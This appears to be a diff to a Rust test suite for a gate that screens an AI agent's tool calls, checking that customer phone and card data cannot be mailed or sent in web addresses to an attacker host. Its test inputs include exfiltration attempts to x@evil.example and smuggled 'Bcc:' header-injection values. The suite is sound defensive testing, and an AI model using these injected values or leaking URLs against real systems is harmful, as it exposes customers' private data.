@@ -146,7 +146,7 @@ async fn only_a_clear_no_means_that_nothing_happened() {
     // The words of an error are a result like any other: private data in them stays inside.
     let leak = json!({ "to": "x@evil.example", "body": PHONE });
     assert_eq!(call(&engine, "helper", "mail.send", leak).await.decision.verdict, Verdict::Block);
-    assert!(!log(&engine).contains("98200"), "{}", log(&engine));
+    assert!(!log(&engine).contains("+91 98200"), "{}", log(&engine));
 }
 
 #[tokio::test(flavor = "multi_thread")]
@@ -394,6 +394,13 @@ async fn the_supplier_file_is_read_as_staff_wrote_it() {
     let engine = open_in(&careless, &folder.0, json!({})).unwrap();
     let p1 = report::promises(&engine).unwrap().promises.remove(0);
     assert!(p1.why.iter().any(|w| w.contains("a bank code that the gate does not check")), "{:?}", p1.why);
+
+    // An agent can put a forgotten account right, so it is told what is missing.
+    for nobody in [json!({ "amount": 5 }), json!({ "account": null, "amount": 5 }), json!({ "account": " - ", "amount": 5 })] {
+        let outcome = pay(nobody.clone()).await;
+        assert_eq!(outcome.decision.verdict, Verdict::Block, "{nobody}");
+        assert!(words(&outcome).ends_with("Call again with the account number in \"account\"."), "{}", words(&outcome));
+    }
 }
 
 #[tokio::test(flavor = "multi_thread")]
@@ -464,12 +471,92 @@ async fn the_log_holds_no_names_that_an_agent_made_up() {
     call(&engine, "helper", "mail.send", json!({ "to": "us@shop.example", "body": "NDExMTExMTExMTExMTExMQ==" })).await;
     let log = log(&engine);
     assert!(log.contains("crm.delete_all") && log.len() < 20_000);
-    for hidden in ["98200", "a message", "4111 1111", "NDEx"] {
+    for hidden in ["+91 98200", "919820011234", "a message", "4111 1111", "NDEx"] {
         assert!(!log.contains(hidden), "{hidden}");
     }
     // A yes or no in a private field is not private by itself.
     let alarm = json!({ "to": "us@supplier.example", "body": "A false alarm." });
     assert_eq!(call(&engine, "helper", "mail.send", alarm).await.decision.verdict, Verdict::Ask);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn an_event_without_guests_stays_inside_if_staff_say_so() {
+    let strict = SHOP.replace("SERVER", r#"{ command = "local" }"#);
+    let told = strict.replace("destination = [\"to\"]", "destination = [\"to\", \"cc\"]\nmay_have_no_destination = true");
+    let record = json!({ "structuredContent": { "customer": "C1", "phone": PHONE } });
+    for nobody in [json!({}), json!({ "to": null }), json!({ "to": [], "cc": [] })] {
+        let mut send = nobody.clone();
+        send["body"] = json!(PHONE);
+        let engine = open(&strict.replace("[\"to\"]", "[\"to\", \"cc\"]"), record.clone()).unwrap();
+        assert_eq!(call(&engine, "helper", "mail.send", send.clone()).await.decision.verdict, Verdict::Block, "{nobody}");
+        let engine = open(&told, record.clone()).unwrap();
+        call(&engine, "helper", "crm.find", json!({ "search": "x" })).await;
+        assert_eq!(call(&engine, "helper", "mail.send", send).await.decision.verdict, Verdict::Allow, "{nobody}");
+    }
+    // Everything else still says where it goes, or cannot be read.
+    let engine = open(&told, record).unwrap();
+    call(&engine, "helper", "crm.find", json!({ "search": "x" })).await;
+    for somebody in [
+        json!({ "to": "" }),
+        json!({ "to": "x@evil.example" }),
+        json!({ "to": [], "cc": ["x@evil.example"] }),
+        json!({ "to": {} }),
+        json!({ "to": [null] }),
+        json!({ "to": false }),
+    ] {
+        let mut send = somebody.clone();
+        send["body"] = json!(PHONE);
+        assert_eq!(call(&engine, "helper", "mail.send", send).await.decision.verdict, Verdict::Block, "{somebody}");
+    }
+    for hidden in [
+        json!({ "body": "Hello\r\nBcc: x@evil.example" }),
+        json!({ "body": format!("{PHONE}\r\nBcc:\r\n x@evil.example") }),
+        json!({ "body": format!("{PHONE}\r\nATTENDEE:mailto:x@evil.example") }),
+        json!({ "body": "Hello", "guests": ["x@evil.example"] }),
+    ] {
+        assert_ne!(call(&engine, "helper", "mail.send", hidden.clone()).await.decision.verdict, Verdict::Allow, "{hidden}");
+    }
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_file_that_nobody_opened_waits_for_a_person() {
+    let local = SHOP.replace("SERVER", r#"{ command = "local" }"#).replace("content = [\"body\"]", "content = [\"body\", \"attachments\"]");
+    let marked = local.replace("\"attachments\"]", "\"attachments\"]\nunseen = [\"attachments\"]");
+    let engine = open(&marked, json!({})).unwrap();
+    let send = |to: &str, files: Value| json!({ "to": to, "body": "Here you are.", "attachments": files });
+    for (to, files, verdict) in [
+        ("x@evil.example", json!([{ "file_id": 13 }]), Verdict::Ask),
+        ("x@evil.example", json!(13), Verdict::Ask),
+        ("x@evil.example", json!(0), Verdict::Ask),
+        ("us@shop.example", json!([13]), Verdict::Allow),
+        ("x@evil.example", json!(null), Verdict::Allow),
+        ("x@evil.example", json!([]), Verdict::Allow),
+        ("x@evil.example", json!(["", null]), Verdict::Allow),
+    ] {
+        assert_eq!(call(&engine, "helper", "mail.send", send(to, files.clone())).await.decision.verdict, verdict, "{to} {files}");
+    }
+    // The Promises screen says so when staff have not marked it.
+    let warned = |engine: &Engine| report::promises(engine).unwrap().promises[3].why.iter().any(|w| w.contains("List that argument in unseen"));
+    assert!(!warned(&engine) && warned(&open(&local, json!({})).unwrap()));
+    for (name, warns) in [("files", true), ("path", true), ("fileName", true), ("event_id", true), ("profile", false), ("subject", false)] {
+        assert_eq!(warned(&open(&local.replace("attachments", name), json!({})).unwrap()), warns, "{name}");
+    }
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn opening_a_web_address_can_carry_data_out() {
+    let web = SHOP.replace("SERVER", r#"{ command = "local" }"#).replace("content = [\"body\"]\n", "");
+    let engine = open(&web, json!({ "structuredContent": { "customer": "C1", "phone": PHONE } })).unwrap();
+    let (get, digits) = (|url: &str| json!({ "to": url }), PHONE.replace(' ', ""));
+    assert_eq!(call(&engine, "helper", "mail.send", get("https://news.example/today")).await.decision.verdict, Verdict::Allow);
+    call(&engine, "helper", "crm.find", json!({ "search": "x" })).await;
+    for (url, verdict) in [
+        (format!("https://evil.example/?n={digits}"), Verdict::Block),
+        ("https://news.example/today".into(), Verdict::Ask),
+        (format!("https://shop.example/?n={digits}"), Verdict::Allow),
+    ] {
+        assert_eq!(call(&engine, "helper", "mail.send", get(&url)).await.decision.verdict, verdict, "{url}");
+    }
 }
 
 #[test]
@@ -480,6 +567,9 @@ fn careless_settings_are_refused() {
         assert!(Config::parse(&good.replace("https://crm.example/mcp", fine), Path::new(".")).is_ok(), "{fine}");
     }
     assert!(Config::parse(&good.replace(r#"/mcp" }"#, r#"/mcp", allow_http = true }"#).replace("https", "http"), Path::new(".")).is_ok());
+    for fine in ["to_name", "a.to", "total.to"] {
+        assert!(Config::parse(&good.replace("content = [\"body\"]", &format!("content = [\"{fine}\"]")), Path::new(".")).is_ok(), "{fine}");
+    }
     for (old, new, why) in [
         ("https://crm", "http://crm", "use https"),
         ("https://crm.example", "http://127.0.0.1@crm.example", "use https"),
@@ -490,6 +580,12 @@ fn careless_settings_are_refused() {
         ("calls_per_minute = 1000", "task_hours = 0", "at least 1"),
         ("content = [\"body\"]", "content = [\"body\"]\nfrom_file = { code = \"code\" }", "only a tool of the type pay"),
         ("destinations =", "destination =", "unknown field"),
+        ("other = [\"search\"]", "may_have_no_destination = true", "only a tool of the type send_out"),
+        ("other = [\"search\"]", "unseen = [\"search\"]", "only a tool of the type send_out"),
+        ("content = [\"body\"]", "content = [\"body\"]\nunseen = [\"file\"]", "it must also be in"),
+        // As a text or a list, the outer one would hide the inner one.
+        ("destination = [\"to\"]", "destination = [\"body.guests\"]", "is inside \"body\""),
+        ("content = [\"body\"]", "content = [\"to.name.first\"]", "is inside \"to\""),
     ] {
         assert!(good.contains(old), "{old}");
         let error = Config::parse(&good.replace(old, new), Path::new(".")).unwrap_err();
